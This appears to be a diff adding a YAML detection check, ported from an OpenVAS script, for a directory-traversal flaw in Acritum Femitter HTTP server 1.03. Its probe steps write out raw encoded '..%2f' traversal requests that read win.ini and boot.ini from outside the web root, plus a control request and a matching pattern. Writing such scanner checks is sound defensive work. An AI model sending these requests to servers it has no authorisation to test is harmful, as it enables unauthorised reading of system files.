@@ -1,0 +1,113 @@
+# Acritum Femitter HTTP server 1.03 — directory traversal with a slash-run prefix
+#
+# The Femitter web server resolves "/////..%2f..%2f..%2f..%2f<file>" outside its document root and returns
+# the named file.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests):
+#   1. The traversal request for windows/win.ini, winnt/win.ini or boot.ini returns the file's content.
+#   2. Control: the same request for a file name that cannot exist must not return a system file, so a catch-all
+#      server is discarded; an unanswered control withholds the finding.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the path.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/gb_femitter_39594.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100590); improvement: nonexistent-file control.
+uid: c57fb7d6-d86b-420f-971d-6473fd675d34
+name: "Acritum Femitter HTTP server slash-run directory traversal"
+description: |
+  Detects the Acritum Femitter HTTP server (1.03) that lets a URL starting with a run of slashes followed by
+  encoded parent-directory sequences read files outside its document root.
+
+  The test requests windows/win.ini, winnt/win.ini and boot.ini through such a traversal and reports the finding when
+  a reply holds the file. The same request for a file that cannot exist is sent as a control and must not return a
+  system file. The test only reads files.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [femitter, traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/39594"
+  # OpenVAS/Greenbone NASL 2010/gb_femitter_39594.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-nt
+    action: set_var
+    var_name: nt
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /////..%2f..%2f..%2f..%2fwindows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: probe-winnt
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /////..%2f..%2f..%2f..%2fwinnt/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: nt
+
+  - id: probe-boot
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /////..%2f..%2f..%2f..%2fboot.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: bi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'wi.connected || nt.connected || bi.connected'
+    send: "GET /////..%2f..%2f..%2f..%2fwindows/{{g.ctl}}.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let a = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let b = if type_of(nt.banner) == "string" { nt.banner } else { "" };
+      let d = if type_of(bi.banner) == "string" { bi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let pat = "(?i)\\[(fonts|extensions|mci extensions|boot loader)\\]";
+      let hit = ereg(pat, a) || ereg(pat, b) || ereg(pat, d);
+      let bad = ereg(pat, c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Acritum Femitter HTTP server slash-run directory traversal"
+        description: "The Femitter web server returned a system file for a URL with a slash-run and encoded parent-directory prefix, while the same request for a file that does not exist did not."
+        remediation: "Replace the Femitter server or restrict access to it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET with an encoded ..%2f traversal returned a Windows system file"
+      stop: true
